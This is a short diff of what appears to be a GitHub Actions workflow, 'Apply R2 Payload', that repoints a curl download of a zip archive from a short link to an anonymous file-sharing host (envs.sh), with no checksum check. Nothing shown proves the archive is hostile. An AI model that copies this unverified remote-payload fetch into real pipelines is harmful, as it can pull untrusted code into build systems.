@@ -1,4 +1,4 @@
-# R2 payload apply trigger 2
+# R2 payload apply trigger 3
 name: Apply R2 Payload
 
 on:
@@ -35,7 +35,7 @@ jobs:
         run: |
           set -euo pipefail
           for i in 1 2 3; do
-            if curl -fsSL --retry 3 --max-time 120 "https://aka.doubaocdn.com/s/I7s1vpaAsC" -o /tmp/r2_payload.zip; then break; fi
+            if curl -fsSL --retry 3 --max-time 90 "https://envs.sh/Q3iH8uzG.zip" -o /tmp/r2_payload.zip; then break; fi
             sleep 5
           done
           test -s /tmp/r2_payload.zip
